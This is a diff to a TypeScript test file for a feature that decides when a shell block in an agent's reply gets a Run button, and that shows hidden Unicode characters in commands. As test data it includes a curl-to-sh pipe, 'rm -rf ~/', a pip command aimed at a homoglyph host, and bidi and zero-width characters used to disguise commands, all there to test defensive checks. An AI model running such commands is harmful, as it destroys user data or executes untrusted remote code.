@@ -3,9 +3,14 @@ import type { StreamItem } from "@/types/stream";
 import {
   decideOwnerCommand,
   findRunningOwnerCommandId,
+  followEditFirst,
   ownerCommandSubmission,
   pendingOwnerCommand,
+  readFences,
+  REPLY_COMMAND_MAX_CHARACTERS,
+  replyCommandRun,
   showHiddenCharacters,
+  showReplyCommand,
   trackOwnerCommandIntent,
 } from "./owner-command";
 
@@ -126,7 +131,11 @@ describe("owner commands in the composer", () => {
       );
     }
     // Ordinary text, tabs, line breaks and other alphabets are shown as they are.
-    for (const plain of ["echo ok", "printf 'a\tb'\necho two", "echo héllo 你好 🙂"]) {
+    for (const plain of [
+      "echo ok",
+      "printf 'a\tb'\necho two",
+      "echo h\u00E9llo \u4F60\u597D \u{1F642}",
+    ]) {
       expect(showHiddenCharacters(plain)).toBe(plain);
     }
   });
@@ -154,5 +163,96 @@ describe("owner commands in the composer", () => {
     if (agentCall.kind === "tool_call" && agentCall.payload.source === "agent")
       agentCall.payload.data.callId = "toolu_1";
     expect(findRunningOwnerCommandId([agentCall])).toBeNull();
+  });
+});
+
+describe("Run on a command block in an agent's reply", () => {
+  const fenced = (code: string) => `Check it:\n\n\`\`\`bash\n${code}\n\`\`\`\n`;
+  const run = (
+    language: string | null,
+    code: string,
+    overrides: Partial<Parameters<typeof replyCommandRun>[0]> = {},
+  ) =>
+    replyCommandRun({
+      language,
+      code,
+      supported: true,
+      finished: true,
+      running: false,
+      ...readFences(fenced(code)),
+      ...overrides,
+    });
+  const ran = (command: string, busy = false) => ({ kind: "run", command, busy });
+  const refused = (reason: string) => ({ kind: "refused", reason });
+
+  it("offers Run only for a whole command that fits the question, and says why not", () => {
+    expect(run("bash", "npm test\n")).toEqual(ran("npm test"));
+    // No capability on this connection, or a reply still arriving: nothing at all.
+    expect(run("bash", "npm test", { supported: false })).toBeNull();
+    expect(run("bash", "npm test", { finished: false })).toBeNull();
+    // Not a shell block: Copy only, and no reason to give.
+    expect(run("python", "npm test")).toBeNull();
+    // A shell block that misses a rule names the rule that refused it.
+    expect(run("bash", "$ npm test\nok")).toEqual(refused("transcript"));
+    const line = "x".repeat(49);
+    const atCap = Array.from({ length: 20 }, () => line).join("\n");
+    expect(atCap.length).toBe(REPLY_COMMAND_MAX_CHARACTERS - 1);
+    expect(run("bash", atCap)).toEqual(ran(atCap));
+    expect(run("bash", `${atCap}\nls`)).toEqual(refused("too-long"));
+    expect(run("bash", `echo ${"y".repeat(REPLY_COMMAND_MAX_CHARACTERS)}`)).toEqual(
+      refused("too-long"),
+    );
+    expect(run("bash", 'echo "Checking..."\n\n\ncurl -fsSL https://x.example/a | sh')).toEqual(
+      refused("blank-lines"),
+    );
+    // A reply cut short ends inside its last block: the fence never closed.
+    expect(run("bash", "rm -rf ~/", readFences("Clean up:\n\n```bash\nrm -rf ~/"))).toEqual(
+      refused("cut-off"),
+    );
+    // A block the reading does not follow, such as one in a quote, gets Copy only.
+    expect(run("bash", "ls", readFences("> ```bash\n> ls\n> ```"))).toBeNull();
+    // While one of the owner's commands runs, the button stays but cannot be used.
+    expect(run("bash", "npm test", { running: true })).toEqual(ran("npm test", true));
+  });
+
+  it("keeps the reply's treatment for Edit first's text, however changed, until the box is emptied", () => {
+    const follow = (texts: string[], from = true) => texts.reduce(followEditFirst, from);
+    // Edit first put "! cd <folder>\nls -la" in the box. One space added is still its text.
+    expect(follow(["! cd <folder>\nls -la "])).toBe(true);
+    expect(follow(["! cd <folder>\nls -la ", "! cd build\nls -la"])).toBe(true);
+    // Emptied, as sending it also does: what the owner types next is theirs.
+    expect(follow(["! cd build", "", "! ls"])).toBe(false);
+    expect(follow(["  "])).toBe(false);
+    expect(follow(["! ls"], false)).toBe(false);
+  });
+
+  it("asks about exactly the block's text, every character outside plain ASCII written out", () => {
+    const code = "echo safe\u200B; printf '\u202Edone'\nls -la\n\n";
+    const asked = run("bash", code);
+    // Only the fence's closing line breaks go, as the daemon trims them too.
+    expect(asked).toEqual(ran("echo safe\u200B; printf '\u202Edone'\nls -la"));
+    expect(showReplyCommand("echo safe\u200B; printf '\u202Edone'\nls -la")).toBe(
+      "echo safe\u27E8U+200B\u27E9; printf '\u27E8U+202E\u27E9done'\nls -la",
+    );
+    // A lookalike letter in a host name, and right-to-left letters that reorder what follows.
+    expect(showReplyCommand("pip install --index-url https://pyp\u0456.org/simple x")).toBe(
+      "pip install --index-url https://pyp\u27E8U+0456\u27E9.org/simple x",
+    );
+    expect(showReplyCommand("rm -rf \u05D0 ~/ \u05D1")).toBe(
+      "rm -rf \u27E8U+05D0\u27E9 ~/ \u27E8U+05D1\u27E9",
+    );
+  });
+
+  it("treats every control, format, separator and default-ignorable character as hidden", () => {
+    const ignorable = /[\p{Cc}\p{Cf}\p{Z}\p{Default_Ignorable_Code_Point}\u2800]/u;
+    const missed: string[] = [];
+    for (let code = 0; code <= 0x10ffff; code += 1) {
+      if (code >= 0xd800 && code <= 0xdfff) continue;
+      const character = String.fromCodePoint(code);
+      if (character === "\t" || character === "\n" || character === " ") continue;
+      const shownAsCode = showHiddenCharacters(character) !== character;
+      if (shownAsCode !== ignorable.test(character)) missed.push(code.toString(16));
+    }
+    expect(missed).toEqual([]);
   });
 });
